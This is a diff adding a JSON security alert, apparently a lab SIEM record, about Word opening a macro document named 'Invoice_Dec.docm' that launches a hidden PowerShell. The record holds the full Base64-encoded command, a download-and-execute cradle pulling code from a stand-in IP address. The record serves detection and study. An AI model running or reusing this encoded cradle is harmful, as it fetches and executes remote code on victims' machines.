@@ -1,0 +1,31 @@
+{
+  "timestamp": "2026-12-11T15:47:03.338+0000",
+  "rule": {
+    "level": 12,
+    "description": "Office application started an encoded PowerShell command",
+    "id": "92004",
+    "mitre": {"id": ["T1059.001", "T1027"], "tactic": ["Execution", "Defense Evasion"]},
+    "groups": ["sysmon", "sysmon_eid1_detections", "windows"],
+    "firedtimes": 1
+  },
+  "agent": {"id": "003", "name": "WS02", "ip": "IP_LAB_22"},
+  "manager": {"name": "SOC-SRV"},
+  "id": "1765468023.70331",
+  "decoder": {"name": "windows_eventchannel"},
+  "data": {
+    "win": {
+      "system": {"providerName": "Microsoft-Windows-Sysmon", "eventID": "1", "computer": "WS02.corp.example", "channel": "Microsoft-Windows-Sysmon/Operational"},
+      "eventdata": {
+        "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "commandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA1ADAALwBhACcAKQA=",
+        "currentDirectory": "C:\\Users\\USER_09\\Documents\\",
+        "user": "CORP\\USER_09",
+        "integrityLevel": "Medium",
+        "parentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "parentCommandLine": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n \"C:\\Users\\USER_09\\Downloads\\Invoice_Dec.docm\" /o \"\"",
+        "hashes": "SHA256=HASH_SHA256_07"
+      }
+    }
+  },
+  "location": "EventChannel"
+}
